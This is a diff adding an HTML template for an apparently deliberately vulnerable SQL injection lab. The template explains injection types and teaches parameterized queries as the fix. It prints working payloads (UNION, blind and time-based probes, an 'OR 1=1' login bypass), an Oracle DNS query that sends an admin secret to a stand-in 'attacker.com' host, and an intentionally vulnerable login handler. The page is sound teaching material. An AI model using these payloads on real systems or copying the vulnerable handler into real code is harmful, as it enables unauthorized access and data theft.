@@ -1,0 +1,200 @@
+{% extends "base.html" %}
+
+{% block title %}Learn SQL Injection - Educational Material{% endblock %}
+
+{% block content %}
+<div class="card" style="padding: 2.5rem; margin-bottom: 2rem;">
+    <h1 style="font-size: 2.5rem; color: var(--neon-cyan); margin-bottom: 1rem; border-bottom: 2px solid rgba(0, 240, 255, 0.1); padding-bottom: 0.5rem; text-shadow: 0 0 10px rgba(0, 240, 255, 0.2);">
+        📖 SQL Injection (SQLi) Vulnerability Guide
+    </h1>
+    <p style="color: var(--text-secondary); font-size: 1.1rem; margin-bottom: 1.5rem;">
+        This reference page breaks down the mechanics, core architecture, impact, and mitigation strategies for SQL Injection vulnerabilities, using our database queries as context.
+    </p>
+
+    <!-- Definition section -->
+    <div class="explain-section">
+        <h2>What is SQL Injection?</h2>
+        <p style="color: var(--text-secondary);">
+            SQL Injection (SQLi) is a critical security vulnerability that occurs when an application accepts user-supplied input and directly embeds it into a Structured Query Language (SQL) statement without proper sanitization or parameter binding. 
+            This allows an attacker to manipulate the structure of the SQL query, leading to unauthorized database command execution.
+        </p>
+    </div>
+
+    <!-- Types of SQL Injection -->
+    <div class="explain-section">
+        <h2>Types of SQL Injection (SQLi)</h2>
+        <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+            SQL Injection vulnerabilities are categorized into three main categories based on how the attacker accesses the exfiltrated data:
+        </p>
+
+        <!-- Category 1 -->
+        <h3 style="color: var(--neon-cyan); font-size: 1.15rem; margin-top: 1rem;">1. In-band SQLi (Classic SQLi)</h3>
+        <p style="color: var(--text-secondary); margin-bottom: 0.5rem;">
+            The attacker uses the exact same channel of communication (e.g. the web browser request and response stream) to inject malicious queries and read the results.
+        </p>
+        <ul style="margin-left: 1.5rem; color: var(--text-secondary); display: flex; flex-direction: column; gap: 0.5rem; margin-bottom: 1rem;">
+            <li>
+                <strong>Union-based SQLi:</strong> Exploits the SQL <code style="color: var(--neon-cyan);">UNION</code> operator to join the results of the application's query with results from other tables.
+                <br><span style="font-size: 0.8rem; color: var(--text-muted);">Example payload used in this lab's search bar:</span>
+                <code style="display: block; font-family: var(--font-mono); font-size: 0.8rem; background: #04080e; padding: 0.4rem; border-radius: 4px; color: var(--neon-red); margin-top: 0.25rem;">
+                    alice%' UNION SELECT id, timestamp, event, severity FROM system_logs --
+                </code>
+            </li>
+            <li>
+                <strong>Error-based SQLi:</strong> Attacker intentionally triggers syntax or operational database errors to force the database engine to output metadata (e.g. table structures or versions) directly in the error page.
+                <br><span style="font-size: 0.8rem; color: var(--text-muted);">Example:</span> Typing a single quote (<code style="color: var(--neon-red); font-weight: bold;">'</code>) into the vulnerable login username field to cause a syntax crash.
+            </li>
+        </ul>
+
+        <!-- Category 2 -->
+        <h3 style="color: var(--neon-cyan); font-size: 1.15rem; margin-top: 1.5rem;">2. Inferential SQLi (Blind SQLi)</h3>
+        <p style="color: var(--text-secondary); margin-bottom: 0.5rem;">
+            The database does not return any query data or database error messages in the application response. The attacker must reconstruct database values by sending logical true/false checks and observing the application's behavior.
+        </p>
+        <ul style="margin-left: 1.5rem; color: var(--text-secondary); display: flex; flex-direction: column; gap: 0.5rem; margin-bottom: 1rem;">
+            <li>
+                <strong>Boolean-based Blind SQLi:</strong> Attacker checks if the application's HTTP response content changes (e.g. loads a profile or returns an empty page) based on whether an injected logical check is true or false.
+                <br><span style="font-size: 0.8rem; color: var(--text-muted);">Example:</span>
+                <code style="display: block; font-family: var(--font-mono); font-size: 0.8rem; background: #04080e; padding: 0.4rem; border-radius: 4px; color: var(--neon-yellow); margin-top: 0.25rem;">
+                    admin' AND (SELECT 1 FROM users WHERE username='admin' AND length(password)=20)=1 --
+                </code>
+            </li>
+            <li>
+                <strong>Time-based Blind SQLi:</strong> Used when the application behaves identically for both true and false queries. Attacker instructs the database to trigger a time delay (sleep) if a logical check is true, measuring the server response latency.
+                <br><span style="font-size: 0.8rem; color: var(--text-muted);">Example (MySQL):</span>
+                <code style="display: block; font-family: var(--font-mono); font-size: 0.8rem; background: #04080e; padding: 0.4rem; border-radius: 4px; color: var(--neon-yellow); margin-top: 0.25rem;">
+                    admin' AND IF(version() LIKE '8.0%', SLEEP(5), 0) --
+                </code>
+            </li>
+        </ul>
+
+        <!-- Category 3 -->
+        <h3 style="color: var(--neon-cyan); font-size: 1.15rem; margin-top: 1.5rem;">3. Out-of-band SQLi (OOB-SQLi)</h3>
+        <p style="color: var(--text-secondary); margin-bottom: 0.5rem;">
+            This is used when the server is completely blind (no response differences) and time-based SQLi is too slow or unstable. The attacker forces the database to initiate an outbound network request (DNS lookup, HTTP server request, or SMB file query) back to an attacker-controlled server to transmit exfiltrated data.
+        </p>
+        <ul style="margin-left: 1.5rem; color: var(--text-secondary); display: flex; flex-direction: column; gap: 0.5rem;">
+            <li>
+                <strong>DNS Out-of-band (Oracle):</strong> Forces the DB to make a DNS lookup, embedding data in the subdomain prefix:
+                <code style="display: block; font-family: var(--font-mono); font-size: 0.8rem; background: #04080e; padding: 0.4rem; border-radius: 4px; color: var(--neon-cyan); margin-top: 0.25rem;">
+                    SELECT UTL_INADDR.get_host_address('leakdata.' || (SELECT secret FROM users WHERE username='admin') || '.attacker.com') FROM dual;
+                </code>
+            </li>
+        </ul>
+    </div>
+
+    <!-- Root cause section -->
+    <div class="explain-section">
+        <h2>The Root Cause</h2>
+        <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+            The root cause of SQL Injection is the <strong>failure to separate code (the SQL command structure) from data (the user input)</strong>.
+        </p>
+        <div style="background: rgba(255, 0, 85, 0.05); border: 1px solid rgba(255, 0, 85, 0.2); padding: 1.25rem; border-radius: 8px; margin-bottom: 1rem;">
+            <strong style="color: var(--neon-red); display: block; margin-bottom: 0.5rem; font-size: 1rem;">❌ The Vulnerable Pattern: String Concatenation</strong>
+            <p style="font-size: 0.9rem; color: var(--text-primary); margin-bottom: 0.5rem;">
+                When an application constructs SQL queries using standard string formatting:
+            </p>
+            <code style="font-family: var(--font-mono); background: #04080e; padding: 0.5rem; display: block; border-radius: 4px; color: #ff80a0; font-size: 0.85rem;">
+                query = "SELECT * FROM users WHERE username = '" + user_input + "' AND password = '" + pass_input + "'"
+            </code>
+            <p style="font-size: 0.9rem; color: var(--text-secondary); margin-top: 0.5rem;">
+                The database interpreter cannot distinguish between the SQL commands written by the developer and the characters supplied by the user. If the user input contains SQL syntax elements (like quotes, comments, or logical keywords), the database processes them as part of the database instruction set.
+            </p>
+        </div>
+    </div>
+
+    <!-- Impacts -->
+    <div class="explain-section">
+        <h2>Business & Technical Impact</h2>
+        <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+            SQL Injection has consistently ranked near the top of the OWASP Top 10 vulnerabilities due to its high severity:
+        </p>
+        <ul style="margin-left: 1.5rem; color: var(--text-secondary); display: flex; flex-direction: column; gap: 0.75rem;">
+            <li>
+                <strong>Bypassing Authentication:</strong> Attackers can bypass login prompts without knowing passwords (as demonstrated in this lab with the <code style="color: var(--neon-cyan);">admin' OR '1'='1</code> statement).
+            </li>
+            <li>
+                <strong>Data Leakage / Theft:</strong> Using statements like <code style="color: var(--neon-cyan);">UNION SELECT</code>, hackers can extract credentials, intellectual property, or personal information of other users stored in adjacent tables.
+            </li>
+            <li>
+                <strong>Data Destruction & Corruption:</strong> Attackers can append stacked queries containing <code style="color: var(--neon-red);">DROP TABLE</code>, <code style="color: var(--neon-red);">DELETE FROM</code>, or update values to lock accounts.
+            </li>
+            <li>
+                <strong>Remote Code Execution (RCE):</strong> Depending on the database privileges and configuration (e.g. MSSQL xp_cmdshell, MySQL INTO OUTFILE), attackers can write files or run shell instructions on the underlying operating system.
+            </li>
+        </ul>
+    </div>
+
+    <!-- Prevention section -->
+    <div class="explain-section">
+        <h2>Prevention: Parameterized Queries</h2>
+        <p style="color: var(--text-secondary); margin-bottom: 1rem;">
+            The primary defense against SQL Injection is using <strong>Parameterized Queries (Prepared Statements)</strong>.
+        </p>
+        <div style="background: rgba(57, 255, 20, 0.05); border: 1px solid rgba(57, 255, 20, 0.2); padding: 1.25rem; border-radius: 8px;">
+            <strong style="color: var(--neon-green); display: block; margin-bottom: 0.5rem; font-size: 1rem;">🛡️ The Secure Pattern: Placeholders</strong>
+            <p style="font-size: 0.9rem; color: var(--text-primary); margin-bottom: 0.5rem;">
+                Placeholders (<code style="color: var(--neon-green);">?</code> or named variables) tell the database engine exactly where input data goes:
+            </p>
+            <code style="font-family: var(--font-mono); background: #04080e; padding: 0.5rem; display: block; border-radius: 4px; color: #a0ffa0; font-size: 0.85rem;">
+                cursor.execute("SELECT * FROM users WHERE username = ? AND password = ?", (user_input, pass_input))
+            </code>
+            <p style="font-size: 0.9rem; color: var(--text-secondary); margin-top: 0.5rem;">
+                When a query is parameterized, the database pre-compiles the SQL syntax before combining it with user values. User input is treated strictly as a literal data value, never as executable code. If the user input contains single quotes or keywords like <code style="color: var(--neon-cyan);">OR</code>, they are simply treated as part of the username string itself.
+            </p>
+        </div>
+    </div>
+
+    <!-- Code comparison block -->
+    <div class="explain-section">
+        <h2>Flask Code Comparison (Behind the Scenes)</h2>
+        <p style="color: var(--text-secondary);">
+            Compare the Python code implemented in this lab to handle the authentication routing for both vulnerable and secure components:
+        </p>
+        
+        <div class="code-comparison-grid">
+            <!-- Vulnerable side -->
+            <div>
+                <div class="code-title vuln">
+                    <span>❌ Vulnerable Route Handler</span>
+                    <span>Direct Concatenation</span>
+                </div>
+                <pre class="code-block"><span class="comment"># Vulnerable backend login handler</span>
+<span class="keyword">def</span> <span class="keyword">login_vulnerable</span>(username, password):
+    conn = get_db_connection()
+    cursor = conn.cursor()
+    
+    <span class="comment"># Dangerous: Formatting query using raw variables</span>
+    query = f<span class="string">"SELECT * FROM users WHERE username = '{username}' AND password = '{password}'"</span>
+    
+    <span class="comment"># Executes directly as written, interpreting injected strings</span>
+    cursor.execute(query)
+    user = cursor.fetchone()
+    
+    <span class="keyword">return</span> user</pre>
+            </div>
+
+            <!-- Secure side -->
+            <div>
+                <div class="code-title secure">
+                    <span>🛡️ Secure Route Handler</span>
+                    <span>Parameterized Bindings</span>
+                </div>
+                <pre class="code-block"><span class="comment"># Secure backend login handler</span>
+<span class="keyword">def</span> <span class="keyword">login_secure</span>(username, password):
+    conn = get_db_connection()
+    cursor = conn.cursor()
+    
+    <span class="comment"># Safe: Parameterized query template using '?' placeholders</span>
+    query = <span class="string">"SELECT * FROM users WHERE username = ? AND password = ?"</span>
+    
+    <span class="comment"># Safe: Input variables are bound separately as tuple elements</span>
+    cursor.execute(query, (username, password))
+    user = cursor.fetchone()
+    
+    <span class="keyword">return</span> user</pre>
+            </div>
+        </div>
+    </div>
+</div>
+{% endblock %}
